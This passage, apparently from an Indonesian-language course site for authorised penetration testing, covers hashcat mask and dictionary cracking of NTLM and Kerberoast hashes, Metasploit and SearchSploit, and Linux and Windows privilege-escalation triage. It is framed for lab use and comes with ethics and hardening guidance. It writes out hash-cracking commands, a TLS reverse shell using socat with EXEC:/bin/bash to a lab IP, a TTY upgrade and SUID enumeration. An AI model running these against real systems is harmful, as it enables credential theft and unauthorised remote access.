+      <li><strong><code>-a 3</code> Brute-Force Mask:</strong> Memetakan charset spesifik per posisi: <code>?l</code> (huruf kecil, 26), <code>?u</code> (kapital, 26), <code>?d</code> (angka, 10), <code>?s</code> (simbol, 33), <code>?a</code> (semua ASCII cetak, 95). Contoh kebijakan klasik 8 karakter <code>?u?l?l?l?l?d?d?s</code> memiliki ruang kunci hanya <code>26 × 26⁴ × 10² × 33 = 39.211.797.600</code> (~3,9×10<sup>10</sup>) — selesai dalam <strong>hitungan detik</strong> pada NTLM di GPU modern!</li>
+      <li><strong><code>-a 6</code> / <code>-a 7</code> Hybrid:</strong> Menggabungkan wordlist + mask (<code>-a 6 wordlist.txt ?d?d?d?d?s</code>) atau mask + wordlist (<code>-a 7 ?u?d wordlist.txt</code>).</li>
+      <li><strong>Custom Charset (<code>-1</code>..<code>-4</code>):</strong> Memangkas keyspace bila struktur kebijakan diketahui, mis. <code>-1 20 ?u?l?l?l?l?l-1?1?d?d</code>.</li>
+    </ul>
+
+    <h4>Matematika Entropi &amp; Benchmark GPU Ilustratif</h4>
+    <p>Untuk password acak seragam sepanjang <code>L</code> dari alfabet berukuran <code>N</code>, entropi Shannon adalah <code>H = L · log₂(N)</code> bit, dan jumlah kombinasi maksimum <code>K = Nᴸ</code>. Rata-rata upaya yang diperlukan adalah <code>K / 2</code>. Perhatikan perbedaan dramatis antara hash <em>tanpa salt &amp; CPU-cheap</em> (NTLM) versus <em>memory-hard</em> (Argon2id): nilai benchmark berikut adalah <strong>ilustrasi orde besaran</strong> untuk kelas 1× GPU workstation modern (mis. RTX 4090) — angka aktual bergantung pada driver, termal, panjang salt, serta parameter cost (<code>m/t/p</code>).</p>
+  </div>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">Shell</span><span class="cf">hashcat_authorized_audit.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Selalu uji benchmark perangkat keras lab terlebih dahulu (tanpa hash target)</span>
+<span class="fn">hashcat</span> -b -m 1000 -m 13100 -m 3200
+
+<span class="cm"># 2. Dictionary + Rules pada hash NTLM dari dump lab terotorisasi</span>
+<span class="fn">hashcat</span> -m 1000 -a 0 lab_ntlm.txt /opt/wordlists/corp_custom.txt -r /usr/share/hashcat/rules/best64.rule -O
+
+<span class="cm"># 3. Kerberoasting TGS RC4 (-m 13100) — hapus -O bila panjang ciphertext &gt; batas optimized kernel</span>
+<span class="fn">hashcat</span> -m 13100 -a 0 lab_tgs_rc4.txt /opt/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+
+<span class="cm"># 4. Mask Attack (-a 3) untuk mengaudit pola kebijakan "Kapital + 5 kecil + 2 digit + 1 simbol"</span>
+<span class="fn">hashcat</span> -m 5600 -a 3 lab_netntlmv2.txt <span class="st">'?u?l?l?l?l?l?d?d?s'</span> --increment --increment-min 8
+
+<span class="cm"># 5. Hybrid Wordlist + Mask (-a 6): kata dasar + 4 digit tahun + simbol</span>
+<span class="fn">hashcat</span> -m 18200 -a 6 lab_asrep.txt /opt/wordlists/kota_id.txt <span class="st">'?d?d?d?d?s'</span>
+
+<span class="cm"># 6. Ekspor statistik kekuatan (TANPA mencetak plaintext ke laporan eksekutif!)</span>
+<span class="fn">hashcat</span> -m 1000 lab_ntlm.txt --show | cut -d: -f2 | awk <span class="st">'{print length($0)}'</span> | sort | uniq -c</pre></div>
+  </div>
+
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Lab — Hashcat Keyspace, Entropy &amp; Illustrative Crack-Time Calculator</div>
+    <div class="viz-body">
+      <p style="font-size:13px;color:var(--text2);margin-bottom:12px;">Bandingkan ketahanan algoritma hash terhadap serangan <em>exhaustive mask</em> di perangkat keras GPU (ilustrasi orde besaran edukatif — bukan benchmark spesifik vendor). Ubah algoritma, profil rig GPU, charset, dan panjang password untuk melihat estimasi waktu &amp; flag Hashcat.</p>
+      <div class="rt4-form-grid">
+        <div class="rt4-field">
+          <label for="rt4_hc_algo">Algoritma / Format Hash</label>
+          <select id="rt4_hc_algo" class="rt4-select">
+            <option value="ntlm">NTLM (-m 1000) — MD4, unsalted</option>
+            <option value="netntlmv2">NetNTLMv2 (-m 5600) — LAN capture</option>
+            <option value="tgs_rc4">Kerberoast RC4 (-m 13100)</option>
+            <option value="tgs_aes">Kerberoast AES-256 (-m 19700)</option>
+            <option value="sha512crypt">SHA-512crypt (-m 1800) — Linux</option>
+            <option value="bcrypt12">bcrypt cost=12 (-m 3200)</option>
+            <option value="argon2id">Argon2id m=64MB,t=3 (-m 34000*)</option>
+          </select>
+        </div>
+        <div class="rt4-field">
+          <label for="rt4_hc_rig">Profil Rig Audit (Ilustrasi)</label>
+          <select id="rt4_hc_rig" class="rt4-select">
+            <option value="1">1× Workstation GPU (RTX 4090-class)</option>
+            <option value="8">8× Rig Enterprise Auditor (cluster)</option>
+            <option value="0.05">Laptop GPU Terbatas (~1/20×)</option>
+          </select>
+        </div>
+        <div class="rt4-field">
+          <label for="rt4_hc_charset">Charset Mask / Kebijakan</label>
+          <select id="rt4_hc_charset" class="rt4-select">
+            <option value="10">Digits saja (?d — N=10)</option>
+            <option value="26">Lowercase (?l — N=26)</option>
+            <option value="36">Lower + Digits (N=36)</option>
+            <option value="62">Alphanumeric (?u?l?d — N=62)</option>
+            <option value="95" selected>Semua ASCII cetak (?a — N=95)</option>
+            <option value="policy">Pola ?u?l×(L-3)?d?d?s (prediktif!)</option>
+          </select>
+        </div>
+        <div class="rt4-field">
+          <label for="rt4_hc_len">Panjang Password (L): <span id="rt4_hc_len_lbl">10</span> char</label>
+          <input id="rt4_hc_len" type="range" min="6" max="20" value="10" style="width:100%;accent-color:#f87171;margin-top:8px;">
+        </div>
+      </div>
+
+      <div class="rt4-grid3">
+        <div class="rt4-kpi">
+          <div class="rt4-kpi-lbl">Entropi Efektif</div>
+          <div class="rt4-kpi-val" id="rt4_hc_entropy">—</div>
+          <div class="rt4-kpi-sub" id="rt4_hc_keyspace">Keyspace: —</div>
+        </div>
+        <div class="rt4-kpi">
+          <div class="rt4-kpi-lbl">Rate Ilustratif</div>
+          <div class="rt4-kpi-val" id="rt4_hc_rate">—</div>
+          <div class="rt4-kpi-sub">Estimasi 50% keyspace (rata-rata)</div>
+        </div>
+        <div class="rt4-kpi">
+          <div class="rt4-kpi-lbl">Estimasi Waktu Crack</div>
+          <div class="rt4-kpi-val" id="rt4_hc_time">—</div>
+          <div class="rt4-kpi-sub" id="rt4_hc_verdict">—</div>
+        </div>
+      </div>
+      <div class="cs-console" id="rt4_hc_cmd"></div>
+      <div class="rt4-inline-note">Catatan * : Pada Hashcat modern (7.x/8.x), nomor mode Argon2id dapat diverifikasi dengan <code>hashcat --help | grep -i argon</code>. Angka waktu adalah batas atas pencarian <em>exhaustive</em> tanpa wordlist; password berbasis kamus (mis. <code>Summer2026!</code>) tetap jatuh jauh lebih cepat melalui <code>-a 0 -r best64.rule</code>!</div>
+    </div>
+  </div>
+
+  <div class="callout danger">
+    <span class="cico">🔒</span>
+    <div class="ctxt">
+      <strong>Higiene Audit Password Terotorisasi (Zero Plaintext Leak)</strong>
+      Saat audit hash selesai: (1) simpan file hash dan <code>hashcat.potfile</code> di disk terenkripsi (LUKS/FileVault) — <em>jangan pernah</em> unggah hash korporat ke layanan online cracking gratis (crackstation/dll.), (2) laporkan <strong>statistik pola &amp; persentase</strong> (mis. <em>&ldquo;34% akun memakai pola Musim+Tahun&rdquo;</em>) atau daftar akun terdampak via kanal terenkripsi ke tim IT, (3) hapus seluruh hash dan potfile sesuai klausul retensi RoE dengan berita acara penghapusan.
+    </div>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan Modul 4.2</h3>
+    <p>Kecepatan cracking ditentukan oleh dua hal: desain algoritma hash (NTLM tidak punya salt &amp; super murah di GPU; Argon2id bersifat memory-hard) dan entropi manusia (kebijakan kompleksitas prediktif seperti <code>?u?l...?d?d?s</code> mudah ditebak rule/mask). Kombinasi passphrase &ge;14 karakter acak, HIBP banned list, gMSA untuk SPN, dan MFA FIDO2 melumpuhkan dampak kebocoran hash.</p>
+    <ul>
+      <li><strong>Latihan 1:</strong> Di kalkulator, ubah panjang dari <code>8</code> ke <code>14</code> karakter pada <em>NTLM (-m 1000)</em> vs <em>Pola ?u?l×(L-3)?d?d?s</em>. Bandingkan lonjakan waktunya!</li>
+      <li><strong>Latihan 2:</strong> Mengapa <code>NetNTLMv2 (-m 5600)</code> tidak bisa digunakan untuk Pass-the-Hash secara langsung, berbeda dengan <code>NTLM (-m 1000)</code>?</li>
+      <li><strong>Latihan 3:</strong> Buat kebijakan minimum password untuk service account non-gMSA agar tahan terhadap Kerberoasting offline hingga bertahun-tahun.</li>
+    </ul>
+  </div>
+</div><!-- /rt4b -->
+
+<!-- =========================================================================
+     4.3 EXPLOITATION FRAMEWORKS & SAFE SHELLS
+     ========================================================================= -->
+<div class="sub" id="rt4c">
+  <div class="subtit"><span class="ac">4.3</span> Exploitation Frameworks &amp; Safe Shells <span class="subid">// Metasploit, SearchSploit, reverse/bind/TLS shells &amp; TTY upgrade</span></div>
+
+  <div class="prose">
+    <p>Tujuan eksploitasi dalam pentest berizin bukanlah &ldquo;mendapatkan shell sebanyak mungkin&rdquo;, melainkan <strong>membuktikan dampak risiko secara minimal, stabil, dan aman terhadap ketersediaan sistem</strong>. Di lingkungan produksi, sering kali keluaran perintah non-destruktif tunggal (mis. <code>id</code>, <code>hostname</code>, atau DNS callback Interactsh) sudah cukup sebagai bukti RCE tanpa perlu membuka sesi interaktif jangka panjang.</p>
+
+    <h4>Arsitektur Modular Metasploit &amp; Disiplin SearchSploit</h4>
+    <p><strong>Metasploit Framework (msfconsole)</strong> memisahkan logika eksploitasi menjadi 7 kelas modul agar dapat diuji dan diaudit secara sistematis:</p>
+  </div>
+
+  <div style="overflow-x:auto">
+    <table class="rt">
+      <thead>
+        <tr>
+          <th>Komponen</th>
+          <th>Peran Teknis</th>
+          <th>Contoh Penggunaan Aman (Lab)</th>
+          <th>Kebisingan EDR/IDS</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><code>auxiliary/</code></td>
+          <td>Pemindaian, enumerasi versi, validasi auth, dan fuzzing tanpa mengeksploitasi memori.</td>
+          <td><code>scanner/smb/smb_version</code>, <code>smb_ms17_010</code></td>
+          <td><span class="cs-badge-amber">Sedang</span></td>
+        </tr>
+        <tr>
+          <td><code>exploit/</code></td>
+          <td>Modul pemicu kerentanan untuk mengeksekusi payload. Biasakan panggil <strong><code>check</code></strong> dulu!</td>
+          <td><code>multi/handler</code> (listener), modul CVE terverifikasi lab</td>
+          <td><span class="cs-badge-red">Tinggi</span></td>
+        </tr>
+        <tr>
+          <td><code>payload/</code></td>
+          <td>Kode yang dijalankan pasca-eksploitasi: <em>Singles</em> (stageless), <em>Stagers</em>, dan <em>Stages</em>.</td>
+          <td><code>cmd/unix/reverse_bash</code>, <code>linux/x64/shell_reverse_tcp</code></td>
+          <td><span class="cs-badge-red">Tinggi</span></td>
+        </tr>
+        <tr>
+          <td><code>post/</code></td>
+          <td>Enumerasi terstruktur pasca-foothold (info OS, rute, sesi, cek PrivEsc).</td>
+          <td><code>multi/recon/local_exploit_suggester</code> (read-only!)</td>
+          <td><span class="cs-badge-amber">Sedang</span></td>
+        </tr>
+        <tr>
+          <td><code>encoder/ &amp; nop/</code></td>
+          <td>Penyesuaian karakter terlarang (bad chars) dan alignment buffer pada riset exploit biner.</td>
+          <td>Riset exploit di lab binary (<em>bukan</em> solusi magis bypass EDR!).</td>
+          <td><span class="cs-badge-blue">Rendah&ndash;Sedang</span></td>
+        </tr>
+        <tr>
+          <td>SearchSploit</td>
+          <td>Indeks offline Exploit-DB lokal. Wajib inspeksi manual kode sumber sebelum uji.</td>
+          <td><code>searchsploit -x 48143</code> (audit baris demi baris!)</td>
+          <td><span class="cs-badge-green">Nol (Offline)</span></td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="viz-wrap">
+    <div class="viz-title">Diagram Alur — Reverse vs Bind Shell &amp; Perbedaan Payload Staged vs Stageless</div>
+    <div class="viz-body">
+      <div class="cs-svg-scroll cs-svg-wide">
+        <svg viewBox="0 0 860 280" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Perbandingan arah koneksi reverse shell versus bind shell dan perbedaan payload staged versus stageless">
+          <rect x="6" y="6" width="848" height="268" rx="12" fill="#0d0e14" stroke="rgba(255,255,255,0.08)"/>
+
+          <!-- Left Panel: Reverse vs Bind -->
+          <rect x="20" y="22" width="404" height="236" rx="10" fill="rgba(255,255,255,0.02)" stroke="rgba(255,255,255,0.07)"/>
+          <text x="36" y="44" font-family="IBM Plex Mono, monospace" font-size="10" font-weight="600" fill="#93c5fd">1. ARAH KONEKSI: REVERSE VS BIND SHELL</text>
+
+          <!-- Reverse -->
+          <rect x="34" y="62" width="110" height="58" rx="8" fill="#1b1c26" stroke="#f59e0b"/>
+          <text x="89" y="86" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="11.5" font-weight="700" fill="#fef3c7">Target Lab</text>
+          <text x="89" y="103" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#cbd5e1">10.10.20.15</text>
+
+          <rect x="190" y="60" width="22" height="62" rx="4" fill="#113022" stroke="#4ade80"/>
+          <text x="201" y="95" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#86efac" transform="rotate(-90 201 95)">FW</text>
+
+          <rect x="266" y="62" width="142" height="58" rx="8" fill="#231215" stroke="#f87171"/>
+          <text x="337" y="86" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="11.5" font-weight="700" fill="#fee2e2">Listener (Lab)</text>
+          <text x="337" y="103" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#fca5a5">10.10.20.99:443 (TLS)</text>
+
+          <line x1="144" y1="88" x2="264" y2="88" stroke="#4ade80" stroke-width="2.2"/>
+          <polygon points="264,88 256,84 256,92" fill="#4ade80"/>
+          <text x="167" y="79" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="7.6" fill="#86efac">OUT</text>
+          <text x="239" y="104" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="7.6" fill="#86efac">Reverse ✓</text>
+
+          <!-- Bind -->
+          <rect x="34" y="158" width="110" height="58" rx="8" fill="#1b1c26" stroke="#f59e0b"/>
+          <text x="89" y="182" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="11.5" font-weight="700" fill="#fef3c7">Target Lab</text>
+          <text x="89" y="199" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#cbd5e1">Listen :5555</text>
+
+          <rect x="190" y="156" width="22" height="62" rx="4" fill="#3f1d24" stroke="#f87171"/>
+          <text x="201" y="191" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#fca5a5" transform="rotate(-90 201 191)">FW</text>
+
+          <rect x="266" y="158" width="142" height="58" rx="8" fill="#1b1c26" stroke="#a78bfa"/>
+          <text x="337" y="182" text-anchor="middle" font-family="DM Sans, sans-serif" font-size="11.5" font-weight="700" fill="#ede9fe">Operator (Lab)</text>
+          <text x="337" y="199" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#c4b5fd">Koneksi masuk</text>
+
+          <line x1="266" y1="187" x2="215" y2="187" stroke="#f87171" stroke-width="2.2" stroke-dasharray="5 3"/>
+          <polygon points="215,187 223,183 223,191" fill="#f87171"/>
+          <text x="239" y="177" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="7.6" fill="#fca5a5">DENY ✕</text>
+          <text x="175" y="242" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#9ca3af">Bind rawan diblokir FW inbound &amp; terbuka bagi pihak lain!</text>
+
+          <!-- Right Panel: Staged vs Stageless -->
+          <rect x="440" y="22" width="400" height="236" rx="10" fill="rgba(255,255,255,0.02)" stroke="rgba(255,255,255,0.07)"/>
+          <text x="456" y="44" font-family="IBM Plex Mono, monospace" font-size="10" font-weight="600" fill="#fde68a">2. PAYLOAD: STAGED (/) VS STAGELESS (_)</text>
+
+          <!-- Staged -->
+          <rect x="458" y="62" width="364" height="78" rx="8" fill="#171622" stroke="rgba(167,139,250,0.45)"/>
+          <text x="474" y="83" font-family="IBM Plex Mono, monospace" font-size="9.5" font-weight="600" fill="#c4b5fd">STAGED: linux/x64/meterpreter/reverse_tcp</text>
+          <rect x="474" y="95" width="110" height="32" rx="5" fill="#231c38" stroke="#a78bfa"/>
+          <text x="529" y="114" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#ede9fe">Stager (kecil ~1KB)</text>
+          <line x1="584" y1="111" x2="626" y2="111" stroke="#a78bfa" stroke-width="1.8"/>
+          <polygon points="626,111 619,107 619,115" fill="#a78bfa"/>
+          <text x="605" y="103" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="7.2" fill="#c4b5fd">tarik</text>
+          <rect x="628" y="95" width="176" height="32" rx="5" fill="#231c38" stroke="#a78bfa"/>
+          <text x="716" y="114" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#ede9fe">Stage penuh (di RAM, berat)</text>
+
+          <!-- Stageless -->
+          <rect x="458" y="156" width="364" height="78" rx="8" fill="#122120" stroke="rgba(45,212,191,0.45)"/>
+          <text x="474" y="177" font-family="IBM Plex Mono, monospace" font-size="9.5" font-weight="600" fill="#99f6e4">STAGELESS: linux/x64/shell_reverse_tcp</text>
+          <rect x="474" y="189" width="330" height="32" rx="5" fill="#0f2f2b" stroke="#2dd4bf"/>
+          <text x="639" y="208" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8.4" fill="#ccfbf1">1 Paket Utuh (Mandiri, stabil di jaringan lambat &amp; netcat)</text>
+          <text x="640" y="246" text-anchor="middle" font-family="IBM Plex Mono, monospace" font-size="8" fill="#9ca3af">Staged cocok saat ruang buffer sempit; stageless lebih stabil &amp; sederhana.</text>
+        </svg>
+      </div>
+    </div>
+  </div>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">Shell</span><span class="cf">safe_shells_and_tty_upgrade.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. SearchSploit + audit statis sebelum menyentuh target lab</span>
+<span class="fn">searchsploit</span> <span class="st">"openssh"</span>
+<span class="fn">searchsploit</span> -x 45233   <span class="cm"># periksa impor jaringan aneh, rm -rf, atau hard-coded IP asing!</span>
+
+<span class="cm"># 2. Reverse shell TERENKRIPSI TLS di lab (mencegah data RoE terbaca cleartext di LAN!)</span>
+<span class="fn">openssl</span> req -x509 -newkey rsa:2048 -keyout lab.key -out lab.crt -days 1 -nodes -subj <span class="st">"/CN=lab.test"</span>
+<span class="fn">cat</span> lab.key lab.crt &gt; lab.pem
+<span class="fn">socat</span> -d -d OPENSSL-LISTEN:4443,cert=lab.pem,verify=0,reuseaddr,fork STDOUT  <span class="cm"># listener lab</span>
+<span class="cm"># Klien lab terotorisasi: socat OPENSSL:10.10.20.99:4443,verify=0 EXEC:/bin/bash,pty,stderr,setsid</span>
+
+<span class="cm"># 3. Upgrade raw shell Linux menjadi full interactive TTY (Tab, Ctrl+C, vim berjalan normal)</span>
+<span class="fn">python3</span> -c <span class="st">'import pty; pty.spawn("/bin/bash")'</span>   <span class="cm"># alternatif: script -qc /bin/bash /dev/null</span>
+<span class="cm"># Tekan Ctrl+Z untuk suspend ke mesin operator, lalu:</span>
+<span class="fn">stty</span> raw -echo; <span class="fn">fg</span>
+<span class="fn">export</span> TERM=xterm; <span class="fn">stty</span> rows 40 cols 120
+
+<span class="cm"># 4. Listener Metasploit standar dengan workspace terpisah per klien</span>
+<span class="fn">msfconsole</span> -q -x <span class="st">"workspace -a corp_lab; use exploit/multi/handler; set LHOST 10.10.20.99; set LPORT 4443; options"</span></pre></div>
+  </div>
+
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Lab — Safe Shell &amp; Payload Decision Explorer</div>
+    <div class="viz-body">
+      <p style="font-size:13px;color:var(--text2);margin-bottom:12px;">Pilih skenario pengujian berizin di bawah ini untuk membandingkan pola shell/verifikasi yang paling aman, alasan teknisnya, serta artefak deteksi Blue Team.</p>
+      <div class="cs-ctrl-row" id="rt4_sh_tabs">
+        <button class="cs-pill-btn active" data-sc="poc">Verifikasi RCE Produksi</button>
+        <button class="cs-pill-btn" data-sc="rev_tls">Lab Egress Only (TLS)</button>
+        <button class="cs-pill-btn" data-sc="staged">Buffer Sempit (Staged)</button>
+        <button class="cs-pill-btn" data-sc="bind">Segmen Inbound Khusus (Bind)</button>
+      </div>
+      <div class="rt4-detail-box" id="rt4_sh_box"></div>
+    </div>
+  </div>
+
+  <div class="callout warn">
+    <span class="cico">⚖️</span>
+    <div class="ctxt">
+      <strong>Etika Evasion &amp; Stabili­tas pada Pengujian Berizin</strong>
+      Dalam pentest standar (<em>Vulnerability Validation</em>), menyamarkan payload secara agresif untuk mengelabui EDR biasanya <strong>tidak diminta</strong> dan justru memicu eskalasi insiden SOC. Sebaliknya, pada <em>Assumed Breach / Red Team Engagement</em> dengan izin tertulis, penguji berkoordinasi via <strong>deconfliction contact</strong> dan mencatat setiap hash/IP biner uji. Jangan pernah memakai <em>bind shell</em> tanpa autentikasi di host produksi — siapa pun di LAN dapat menyambung ke port tersebut!
+    </div>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan Modul 4.3</h3>
+    <p>Gunakan <code>check</code> sebelum <code>run</code> di Metasploit, selalu baca kode PoC SearchSploit secara menyeluruh, enkripsi saluran shell pengujian agar data klien tidak bocor cleartext, dan utamakan bukti non-destruktif pada sistem produksi.</p>
+    <ul>
+      <li><strong>Latihan 1:</strong> Bandingkan kapan payload <code>staged</code> (<code>/</code>) gagal terhubung dengan handler <code>netcat</code> biasa, sementara <code>stageless</code> (<code>_</code>) berhasil.</li>
+      <li><strong>Latihan 2:</strong> Praktikkan langkah upgrade TTY menggunakan <code>script -qc /bin/bash /dev/null</code> + <code>stty raw -echo; fg</code> pada dua terminal lab lokal Anda.</li>
+      <li><strong>Latihan 3:</strong> Tuliskan 3 baris aturan deteksi Sysmon (Event ID <code>1</code> / <code>3</code>) yang dapat menangkap spawn shell dari user web <code>www-data</code> atau <code>w3wp.exe</code>.</li>
+    </ul>
+  </div>
+</div><!-- /rt4c -->
+
+<!-- =========================================================================
+     4.4 LINUX PRIVILEGE ESCALATION DEEP-DIVE
+     ========================================================================= -->
+<div class="sub" id="rt4d">
+  <div class="subtit"><span class="ac">4.4</span> Linux Privilege Escalation Deep-Dive <span class="subid">// SUID, sudo, capabilities, timers, NFS, Docker socket &amp; kernel triage</span></div>
+
+  <div class="prose">
+    <p>Memperoleh shell sebagai <code>www-data</code> atau user layanan rendah di server Linux (<code>10.10.20.15</code>) barulah setengah jalan. <strong>Privilege Escalation</strong> adalah proses sistematis menemukan kesalahan konfigurasi hak akses lokal, jalur eksekusi, atau kerentanan kernel untuk meningkatkan hak ke <code>root</code>. Kesalahan pemula adalah langsung menjatuhkan <code>linpeas.sh</code> dan membanjiri terminal dengan ribuan baris warna-warni — praktisi senior selalu memulai dengan <strong>triase manual 2 menit</strong> terlebih dahulu.</p>
+
+    <h4>Disiplin Urutan Enumerasi Manual (Sebelum LinPEAS)</h4>
+  </div>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">Shell</span><span class="cf">linux_privesc_manual_triage.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Identitas, grup (cek docker/lxd/adm/disk!), kernel &amp; distribusi (cek backport!)</span>
+<span class="fn">id</span>; <span class="fn">uname</span> -a; <span class="fn">cat</span> /etc/os-release; <span class="fn">env</span>
+
+<span class="cm"># 2. Hak sudo &amp; SUID/SGID (bandingkan terhadap binary standar distro)</span>
+<span class="fn">sudo</span> -l
+<span class="fn">find</span> / -perm -4000 -type f 2&gt;/dev/null | sort
+
+<span class="cm"># 3. Linux Capabilities &amp; tugas terjadwal (cron + systemd timers)</span>
+<span class="fn">getcap</span> -r / 2&gt;/dev/null
+<span class="fn">ls</span> -la /etc/cron* /var/spool/cron/crontabs 2&gt;/dev/null
+<span class="fn">systemctl</span> list-timers --all 2&gt;/dev/null
+
+<span class="cm"># 4. Writable systemd units, PATH directories, NFS exports &amp; Docker socket</span>
+<span class="fn">find</span> /etc/systemd/system -writable -type f 2&gt;/dev/null
+<span class="fn">cat</span> /etc/exports 2&gt;/dev/null          <span class="cm"># waspadai opsi no_root_squash!</span>
+<span class="fn">ls</span> -la /var/run/docker.sock 2&gt;/dev/null
+
+<span class="cm"># 5. LinPEAS terarah (jalankan dari /dev/shm atau RAM, simpan log &amp; hapus usai analisis!)</span>
+<span class="cm"># Hindari membiarkan file skrip tertinggal di /tmp pada target produksi!</span></pre></div>
+  </div>
+
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Lab — Linux PrivEsc Deep-Dive Explorer &amp; Hardening Tracker (8 Vektor)</div>
+    <div class="viz-body">
+      <p style="font-size:13px;color:var(--text2);margin-bottom:10px;">Saring berdasarkan tingkat risiko atau klik setiap vektor untuk membedah perintah deteksi, mekanisme eskalasi, remediasi konkret, serta sinyal <code>auditd</code>/Wazuh. Centang <em>Terkoreksi</em> untuk menghitung penurunan paparan risiko host Linux.</p>
+      <div class="cs-ctrl-row" id="rt4_lx_filters">
+        <button class="cs-pill-btn active" data-risk="all">Semua (8)</button>
+        <button class="cs-pill-btn" data-risk="Kritis">Kritis</button>
+        <button class="cs-pill-btn" data-risk="Tinggi">Tinggi</button>
+        <button class="cs-pill-btn" data-risk="Sedang">Sedang</button>
+        <span style="margin-left:auto;font-family:'IBM Plex Mono',monospace;font-size:11px;color:var(--text3);" id="rt4_lx_score">Paparan: 100% (8/8 aktif)</span>
+      </div>
+      <div class="cs-meter-track" style="margin-bottom:14px;">
+        <div class="cs-meter-fill" id="rt4_lx_meter" style="width:100%;background:var(--coral);"></div>
+      </div>
+      <div class="cs-split-2">
+        <div class="rt4-card-list" id="rt4_lx_list"></div>
+        <div class="rt4-detail-box" id="rt4_lx_detail"></div>
+      </div>
+    </div>
+  </div>
+
+  <div class="callout danger">
+    <span class="cico">💥</span>
+    <div class="ctxt">
+      <strong>Triase Kernel CVE: Jangan Asal Jalankan Exploit Kernel di Produksi!</strong>
+      Output <code>uname -a</code> sering mengecoh karena vendor distro seperti Ubuntu, Debian, dan RHEL melakukan <strong>security backporting</strong> tanpa menaikkan nomor versi mayor kernel (verifikasi lewat <code>apt changelog linux-image-...</code> atau <code>rpm -q --changelog kernel</code>). Lebih penting lagi, eksploitasi race/memory kernel (kelas DirtyPipe/DirtyCow) dapat memicu <strong>kernel panic</strong> dan menjatuhkan server produksi. Di engagement klien, cukup laporkan versi + bukti ketiadaan patch — uji PoC kernel hanya di klon lab terisolasi!
+    </div>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan Modul 4.4</h3>
+    <p>Mayoritas eskalasi hak di Linux modern terjadi karena salah konfigurasi operasional (<code>sudo</code> terlalu luas, bit SUID pada skrip/biner custom, <code>cap_setuid</code>, unit systemd writable, NFS <code>no_root_squash</code>, atau akses ke <code>docker.sock</code>), bukan karena 0-day kernel. Pengamanan konsisten dengan CIS Benchmark + <code>nosuid,nodev,noexec</code> + <code>auditd</code> memangkas jalur PrivEsc secara drastis.</p>
+    <ul>
+      <li><strong>Latihan 1:</strong> Pada explorer di atas, klik vektor <em>Docker Socket / Group Escape</em> dan jelaskan mengapa anggota grup <code>docker</code> secara praktis setara dengan <code>root</code>.</li>
+      <li><strong>Latihan 2:</strong> Jelaskan perbedaan flag <code>root_squash</code> dan <code>no_root_squash</code> pada <code>/etc/exports</code> NFS jika penyerang punya akses <code>root</code> di mesin lab lain pada jaringan yang sama.</li>
+      <li><strong>Latihan 3:</strong> Audit file <code>/etc/sudoers.d/*</code> pada VM lab Linux Anda dan tulis satu aturan <code>sudo</code> yang aman (tanpa wildcard) untuk me-restart layanan web.</li>
+    </ul>
+  </div>
+</div><!-- /rt4d -->
+
+<!-- =========================================================================
+     4.5 WINDOWS PRIVILEGE ESCALATION DEEP-DIVE
+     ========================================================================= -->
+<div class="sub" id="rt4e">
+  <div class="subtit"><span class="ac">4.5</span> Windows Privilege Escalation Deep-Dive <span class="subid">// token impersonation, service ACLs, DPAPI, DLL hijack &amp; Seatbelt/winPEAS</span></div>
+
+  <div class="prose">
+    <p>Eskalasi hak lokal di Windows berputar di sekitar dua sumbu: <strong>hak istimewa token (<em>Token Privileges</em>)</strong> milik akun layanan (mis. IIS <code>w3wp.exe</code> atau SQL Server) dan <strong>ACL objek Windows</strong> (layanan, kunci Registry, folder startup, Scheduled Task, serta urutan pencarian DLL). Memahami cara kerja <code>SeImpersonatePrivilege</code>, <em>Unquoted Service Path</em>, dan penyimpanan kredensial <strong>DPAPI</strong> jauh lebih tahan lama daripada menghafal nama satu tool Potato tertentu.</p>
+
+    <h4>Urutan Triase Manual Windows (Sebelum winPEAS / Seatbelt)</h4>
+  </div>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">CMD / PowerShell</span><span class="cf">windows_privesc_triage.ps1</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Cek identitas, grup lokal, dan Token Privileges (cari SeImpersonate / SeBackup / SeRestore!)</span>
+<span class="fn">whoami</span> /all
+
